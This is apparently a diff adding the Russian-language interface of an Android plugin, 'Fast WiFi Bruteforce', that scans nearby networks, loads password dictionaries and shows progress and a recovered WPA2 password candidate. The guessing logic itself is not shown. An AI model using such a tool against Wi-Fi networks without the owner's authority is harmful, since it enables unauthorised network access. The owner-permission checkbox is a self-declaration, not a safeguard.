+        available = not self._busy
+        ssid = self._text(self._network.get("ssid")) or "не выбрана"
+        sec_code = self._network.get("security", "unknown")
+        sec_name = self.SECURITY_NAMES.get(sec_code, "—")
+        sec_emoji = self.SECURITY_EMOJI.get(sec_code, "❔")
+
+        known = 0
+        unknown = False
+        for path in self._enabled_dicts:
+            value = self._dicts.get(path, {}).get("valid")
+            if value is None:
+                unknown = True
+            else:
+                known += int(value)
+        count_text = "{:,}".format(known).replace(",", " ")
+        if unknown:
+            count_text += " + ?"
+
+        if self._shizuku_ok:
+            sh_emoji, sh_status, sh_color = "🟢", "Shizuku работает", "success"
+        elif self._uid:
+            sh_emoji, sh_status, sh_color = "🔴", "Shizuku недоступен", "error"
+        else:
+            sh_emoji, sh_status, sh_color = "⚪", "Shizuku не проверен", "secondary"
+
+        ol = self._outcome.lower()
+        if ("прервана" in ol or "ошибка" in ol or "отказ" in ol
+                or "провал" in ol):
+            out_color = "error"
+        elif "найден" in ol or "выполняется" in ol:
+            out_color = "success"
+        else:
+            out_color = "secondary"
+
+        # ── Hero-карточка ──
+        children = [
+            ui.card([
+                ui.text("📶  Fast WiFi Bruteforce", "headlineSmall"),
+                ui.text("Проверка WPA2-PSK через Shizuku",
+                        "bodySmall", color="secondary"),
+                ui.text(sh_emoji + "  " + sh_status, "titleMedium",
+                        color=sh_color),
+                ui.text("Статус: " + self._outcome, "bodyMedium",
+                        color=out_color),
+                ui.row([
+                    self._button(ui, "🔧 Shizuku",
+                                 self._launch, self._diagnose,
+                                 enabled=available),
+                    self._button(ui, "📡 К сетям",
+                                 self._go, "networks",
+                                 enabled=available, style="filled"),
+                ]),
+            ]),
+        ]
+
+        # ── Сеть ──
+        if self._network.get("ssid"):
+            children.append(ui.card([
+                ui.text("🎯  ВЫБРАННАЯ СЕТЬ", "labelSmall", color="secondary"),
+                ui.text(sec_emoji + "  " + ssid, "titleLarge"),
+                ui.text(sec_name, "bodyMedium",
+                        color="success" if sec_code == "psk" else "warning"),
+                ui.button("🔄  Сменить сеть",
+                          self._bind(self._go, "networks"),
+                          style="tonal"),
+            ]))
+        else:
+            children.append(ui.card([
+                ui.text("🎯  СЕТЬ НЕ ВЫБРАНА", "labelSmall",
+                        color="secondary"),
+                ui.text("Отсканируй и выбери WPA2-Personal сеть",
+                        "bodyMedium", color="secondary"),
+                ui.button("📡  Перейти к сетям",
+                          self._bind(self._go, "networks"),
+                          style="filled"),
+            ]))
+
+        # ── Словари (без вложенных row+column с fill) ──
+        dict_count = len(self._enabled_dicts)
+        dict_info = "Включено словарей: {}".format(dict_count)
+        dict_detail = "Допустимых паролей: " + count_text
+        children.append(ui.card([
+            ui.text("📚  СЛОВАРИ", "labelSmall", color="secondary"),
+            ui.text(dict_info, "titleMedium"),
+            ui.text(dict_detail, "bodySmall", color="secondary"),
+            ui.button("📚  Управление словарями",
+                      self._bind(self._go, "dicts"),
+                      enabled=available),
+        ]))
+
+        # ── Проверка ──
+        children.append(ui.card([
+            ui.text("🔐  ПРОВЕРКА СЕТИ", "labelSmall", color="secondary"),
+            ui.checkbox(checked=self._consent,
+                        on_change=self._value(self._set_consent, refresh=True),
+                        title="Есть разрешение владельца сети",
+                        subtitle="Проверка меняет Wi-Fi-подключение",
+                        enabled=available),
+            ui.slider(value=self._settle,
+                      on_change=self._value(self._set_settle, refresh=True),
+                      minimum=3, maximum=20, steps=17,
+                      title="⏱  Ожидание подключения: {} с".format(
+                          int(self._settle))),
+            ui.text("Между попытками 0.5 с. Пауза на каждую попытку.",
+                    "bodySmall", color="secondary"),
+            ui.row([
+                self._button(ui, "▶️  НАЧАТЬ", self._start_audit,
+                             enabled=available, style="filled"),
+                self._button(ui, "⏹  СТОП", self._stop_work,
+                             enabled=self._busy, style="text"),
+            ]),
+        ]))
+
+        # ── Прогресс (без вложенных row с ui.text) ──
+        if self._total or self._running:
+            fraction = min(1.0, self._checked / max(self._total, 1))
+            pct = fraction * 100
+            filled = int(fraction * 20)
+            bar = "█" * filled + "░" * (20 - filled)
+            children.append(ui.card([
+                ui.text("⚡  ПРОГРЕСС", "labelSmall", color="secondary"),
+                ui.text("{}  {:.1f}%".format(bar, pct), "titleMedium"),
+                ui.text("{} / {}  ·  {:.2f} п/с".format(
+                    self._checked, self._total, self._speed), "bodyMedium"),
+                ui.text("⏳  Осталось: " + self._format_eta(self._eta),
+                        "bodySmall", color="secondary"),
+            ]))
+
+        # ── Кандидат ──
+        if self._found_password:
+            flash = (time.time() - self._copy_flash) < 3
+            children.append(ui.card([
+                ui.text("🎯  КАНДИДАТ НАЙДЕН", "labelSmall",
+                        color="success"),
+                ui.text("Требует отдельной проверки — не подтверждённый",
+                        "bodySmall", color="warning"),
+                ui.text(self._found_password if self._reveal
+                        else "••••••••", "headlineSmall"),
+                ui.row([
+                    self._button(ui, "👁  Скрыть" if self._reveal
+                                 else "👁  Показать", self._toggle_reveal),
+                    self._button(ui, "✅ Скопировано" if flash
+                                 else "📋 Копировать",
+                                 self._copy_candidate, enabled=available),
+                ]),
+                ui.button("🗑  Очистить",
+                          self._bind(self._clear_candidate),
+                          enabled=available, style="text"),
+            ]))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    # ── Сети ──
+
+    def _networks_ui(self, ui):
+        available = not self._busy
+        networks = list(self._networks)
+
+        children = [ui.card([
+            ui.text("📡  СКАНИРОВАНИЕ СЕТЕЙ", "labelSmall",
+                    color="secondary"),
+            ui.text("Последнее: "
+                    + (self._scan_time or "ещё не сканировалось"),
+                    "bodySmall", color="secondary"),
+            self._button(ui,
+                         "⏳  Сканирую…" if self._scanning
+                         else "🔍  Сканировать сети",
+                         self._begin_scan, enabled=available,
+                         style="filled"),
+        ])]
+
+        children.append(ui.text_field(
+            value=self._network_filter,
+            on_change=self._value(self._set_filter),
+            label="🔎  Фильтр по SSID или BSSID"))
+
+        query = self._network_filter.strip().casefold()
+        visible = [item for item in networks
+                   if not query
+                   or query in item["ssid"].casefold()
+                   or query in item["bssid"].casefold()]
+
+        if networks:
+            children.append(ui.text("Показано: {} / {}".format(
+                len(visible), len(networks)), "bodySmall",
+                color="secondary"))
+
+        if not visible:
+            msg = "📡  Нажмите «Сканировать сети»"
+            if query and networks:
+                msg = "🔍  По фильтру ничего не найдено"
+            elif self._scan_attempted:
+                msg = "⚠️  Нет результатов. Проверь Wi-Fi."
+            children.append(ui.card([
+                ui.text(msg, "bodyMedium", color="secondary"),
+            ]))
+
+        selected_bssid = self._network.get("bssid")
+        for network in visible:
+            selected = bool(selected_bssid) and network["bssid"] == selected_bssid
+            hidden = not network["ssid"]
+            name = network["ssid"] or "🔒 Скрытая сеть"
+            sec = network["security"]
+            sec_icon = self.SECURITY_EMOJI.get(sec, "❔")
+            sec_name = self.SECURITY_NAMES.get(sec, "—")
+            sec_color = ("success" if sec == "psk"
+                         else "warning" if sec == "eap"
+                         else "secondary")
+
+            card_children = [
+                ui.text(sec_icon + "  " + ("✓ " if selected else "") + name,
+                        "titleMedium",
+                        color="primary" if selected else None),
+                ui.text("{}  ·  {}  ·  {} dBm".format(
+                    sec_name, self._band(network["frequency"]),
+                    network["rssi"]), "bodySmall", color=sec_color),
+                ui.text(self._signal(network["rssi"]), "bodySmall",
+                        color="secondary"),
+                ui.text(network["bssid"], "labelSmall", color="muted"),
+            ]
+
+            if hidden:
+                card_children.append(ui.text(
+                    "⚠️  SSID отсутствует — выбрать нельзя",
+                    "bodySmall", color="warning"))
+
+            card_children.append(self._button(
+                ui, "✓  Выбрана" if selected else "✅  Выбрать эту сеть",
+                lambda n=network: self._select_network(n),
+                enabled=available and not hidden,
+                style="filled" if selected else "tonal"))
+
+            children.append(ui.card(card_children))
+
+        children.append(ui.button(
+            "🔼  Скрыть исходный ответ" if self._show_raw
+            else "📄  Исходный ответ",
+            self._bind(self._toggle_raw), style="text"))
+
+        if self._show_raw:
+            children.append(ui.card([
+                ui.text("Не разобрано строк: {}".format(
+                    self._scan_unparsed), "bodySmall", color="secondary"),
+                ui.text((self._scan_raw or "(пусто)")[:3000],
+                        "labelSmall", color="secondary"),
+            ]))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    # ── Словари ──
+
+    def _dicts_ui(self, ui):
+        available = not self._busy
+        children = [ui.card([
+            ui.text("📚  СЛОВАРИ", "labelSmall", color="secondary"),
+            ui.text("До 16 файлов · до 10 МБ каждый · до 200 000 паролей",
+                    "bodySmall", color="secondary"),
+            ui.row([
+                self._button(ui, "📂  Добавить файл", self._open_browser,
+                             enabled=available, style="filled"),
+                self._button(ui, "🔍  Найти .txt", self._go, "search",
+                             enabled=available),
+            ]),
+        ])]
+
+        if not self._dicts:
+            children.append(ui.card([
+                ui.text("📭  Словарей пока нет", "titleMedium"),
+                ui.text("Открой Download или найди .txt на устройстве",
+                        "bodySmall", color="secondary"),
+            ]))
+
+        for path, item in list(self._dicts.items()):
+            count = item.get("count")
+            valid = item.get("valid")
+            enabled = path in self._enabled_dicts
+            mark = "✅" if enabled else "⭕"
+            detail = ("Будет перечитан при запуске" if valid is None
+                      else "Строк: {} · валидных: {}".format(count, valid))
+
+            children.append(ui.card([
+                ui.text(mark + "  " + item["name"], "titleMedium"),
+                ui.text(detail, "bodySmall", color="secondary"),
+                ui.text(path, "labelSmall", color="muted"),
+                ui.row([
+                    self._button(ui,
+                                 "🚫  Отключить" if enabled else "✅  Включить",
+                                 lambda p=path, e=enabled:
+                                 self._enable_dictionary(p, not e),
+                                 enabled=available,
+                                 style="tonal" if enabled else "filled"),
+                    self._button(ui, "🗑  Убрать",
+                                 lambda p=path: self._delete_dictionary(p),
+                                 enabled=available, style="text"),
+                ]),
+            ]))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    # ── Браузер файлов ──
+
+    def _browser_ui(self, ui):
+        available = not self._busy
+        parent = ("/sdcard" if self._folder == "/sdcard"
+                  else os.path.dirname(self._folder))
+
+        children = [
+            ui.button("←  К словарям",
+                      self._bind(self._go, "dicts"),
+                      style="filled"),
+            ui.card([
+                ui.text("📂  ФАЙЛЫ", "labelSmall", color="secondary"),
+                ui.text(self._folder, "bodyMedium", color="primary"),
+                ui.row([
+                    self._button(ui, "⬆  Выше", self._open_browser, parent,
+                                 enabled=available),
+                    self._button(ui, "🔍  Поиск",
+                                 self._go, "search",
+                                 enabled=available),
+                ]),
+                ui.row([
+                    self._button(ui, "📥 Download", self._open_browser,
+                                 "/sdcard/Download", enabled=available,
+                                 style="text"),
+                    self._button(ui, "📄 Documents", self._open_browser,
+                                 "/sdcard/Documents", enabled=available,
+                                 style="text"),
+                ]),
+            ]),
+        ]
+
+        visible = 0
+        for entry in list(self._files):
+            path = entry["path"]
+            is_folder = entry["folder"]
+            if not is_folder and not entry["name"].lower().endswith(".txt"):
+                continue
+            visible += 1
+
+            if is_folder:
+                cb = self._bind(self._open_browser, path)
+                label = "📂  Открыть папку"
+                emoji = "📁"
+            else:
+                cb = self._bind(self._launch,
+                                lambda p=path: self._import_dictionary(p))
+                label = "➕  Добавить словарь"
+                emoji = "📄"
+
+            children.append(ui.card([
+                ui.text(emoji + "  " + entry["name"], "titleMedium"),
+                ui.button(label, cb, enabled=available, style="tonal"),
+            ]))
+
+        if visible == 0:
+            children.append(ui.card([
+                ui.text("📭  В папке нет .txt файлов",
+                        "bodyMedium", color="secondary"),
+            ]))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    # ── Поиск ──
+
+    def _search_ui(self, ui):
+        available = not self._busy
+        children = [
+            ui.button("←  К словарям",
+                      self._bind(self._go, "dicts"),
+                      style="filled"),
+            ui.card([
+                ui.text("🔍  ПОИСК .TXT ФАЙЛОВ", "labelSmall",
+                        color="secondary"),
+                ui.text("Введите часть имени или ищите все .txt",
+                        "bodySmall", color="secondary"),
+                ui.text_field(value=self._query,
+                              on_change=self._value(self._set_query),
+                              label="Часть имени файла"),
+                ui.slider(value=self._depth,
+                          on_change=self._value(self._set_depth, refresh=True),
+                          minimum=2, maximum=6, steps=3,
+                          title="Глубина поиска: {}".format(self._depth)),
+                ui.row([
+                    self._button(ui, "🔍  Искать", self._launch,
+                                 lambda: self._search_files(False),
+                                 enabled=available, style="filled"),
+                    self._button(ui, "📄  Все .txt", self._launch,
+                                 lambda: self._search_files(True),
+                                 enabled=available),
+                ]),
+            ]),
+        ]
+
+        if self._results:
+            children.append(ui.text("Найдено файлов: {}".format(
+                len(self._results)), "titleMedium", color="success"))
+            for path in list(self._results):
+                children.append(ui.card([
+                    ui.text("📄  " + os.path.basename(path), "titleMedium"),
+                    ui.text(path, "labelSmall", color="muted"),
+                    self._button(ui, "➕  Добавить словарь", self._launch,
+                                 lambda p=path: self._import_dictionary(p),
+                                 enabled=available, style="filled"),
+                ]))
+        else:
+            children.append(ui.card([
+                ui.text("Пока ничего не найдено", "bodyMedium",
+                        color="secondary"),
+                ui.text("Введите имя или нажмите «Все .txt»",
+                        "bodySmall", color="muted"),
+            ]))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    # ─────────────────── Точка входа ───────────────────
+
+    def screen_main(self, ui, api, state):
+        try:
+            self.api = api
+            if not self._ready:
+                return ui.scaffold(
+                    title="Fast WiFi Bruteforce",
+                    content=ui.text(self._init_error or "Плагин не готов",
+                                    "bodyMedium", color="warning"))
+
+            renderers = {
+                "main": self._main_ui,
+                "networks": self._networks_ui,
+                "dicts": self._dicts_ui,
+                "browser": self._browser_ui,
+                "search": self._search_ui,
+                "logs": self._logs_ui,
+            }
+            renderer = renderers.get(self._page, self._main_ui)
+
+            children = [self._navigation(ui)]
+            children.extend(renderer(ui))
+
+            return ui.scaffold(
+                title="Fast WiFi Bruteforce",
+                content=ui.lazy_column(children, padding=16, spacing=10))
+
+        except Exception as exc:
+            self._log("error", "UI: " + str(exc)[:240])
+            return ui.scaffold(
+                title="Fast WiFi Bruteforce",
+                content=ui.column([
+                    ui.text("Ошибка UI", "titleLarge", color="error"),
+                    ui.text(str(exc)[:300], "bodySmall", color="warning"),
+                    ui.button("🏠  На главную",
+                              self._bind(self._go, "main"),
+                              style="tonal"),
+                ], padding=16, spacing=10, fill_max_size=False))
